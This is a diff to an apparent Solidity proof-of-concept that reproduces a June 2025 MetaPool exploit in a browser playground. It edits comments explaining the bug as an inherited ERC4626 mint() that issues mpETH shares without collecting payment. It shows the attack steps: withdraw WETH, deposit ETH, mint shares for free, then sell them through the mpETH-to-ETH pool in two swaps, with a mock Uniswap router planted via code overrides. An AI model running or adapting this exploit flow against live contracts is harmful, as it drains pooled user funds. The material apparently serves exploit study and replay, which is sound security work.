@@ -3,17 +3,17 @@ pragma solidity ^0.8.15;
 
 // Playground-trimmed MetaPool exploit (June 2025).
 //
-// Historical PoC ends with Uniswap V3 exactInputSingle on the residual 10 mpETH
-// — that leg alone is millions of opcodes and OOMs the browser. The CORE bug is
-// same-block mint→swapmpETHforETH priced from convertToAssets with no holding
-// period (LiquidUnstakePool).
-//
-// This synthetic keeps the historical 200 WETH flash + 107 ETH deposit + mint +
-// two MetaPool pool swaps, and routes the 10-ether remainder through a MINI
-// SwapRouter installed via codeOverrides at the real SwapRouter02 address.
-// The mini router just transferFrom's mpETH and pays WETH 1:1 (seeded in setup),
-// preserving profit > 0 and the vulnerability locator on LiquidUnstakePool
-// without the real Uniswap V3 math.
+// Historical PoC ends with Uniswap V3 exactInputSingle on the residual 10 mpETH.       
+// That leg alone is millions of opcodes and OOMs the browser. The bug is in mint()       
+// of the mpETH vault: it is inherited from ERC4626 and mints shares, but nobody      
+// takes the ETH or WETH for them.      
+//       
+// This synthetic keeps the historical 200 WETH flash → 107 ETH deposit → mint +      
+// two MetaPool pool swaps, and sends the 10-ether remainder through a MINI      
+// SwapRouter installed via codeOverrides at the real SwapRouter02 address.      
+// The mini router just takes the mpETH and pays WETH 1:1 (seeded in setup),      
+// without the real Uniswap V3 math.      
+//      
 
 interface IERC20 {
     function balanceOf(address) external view returns (uint256);
@@ -111,12 +111,12 @@ contract MetaPoolExploit {
         IMpEthPool mpEthPool = IMpEthPool(MPETH_TO_ETH_POOL);
         IV3SwapRouter v3SwapRouter = IV3SwapRouter(UNISWAP_V3_ROUTER);
 
-        // Step 1–3: historical deposit + mint (mint needs the ~107 ETH path).
+        // Step 1-3: a paid deposit → mint() for free (the bug).              
         weth.withdraw(107 ether);
         uint256 amount = mpEth.depositETH{value: 107 ether}(address(this));
         mpEth.mint(amount, address(this));
 
-        // Step 4: MetaPool pool swaps (the vulnerable path).
+        // Step 4: sell the free mpETH for ETH.              
         mpEth.approve(MPETH_TO_ETH_POOL, type(uint256).max);
         mpEthPool.swapmpETHforETH(97 ether, 0);
         mpEthPool.swapmpETHforETH(9.6 ether, 0);
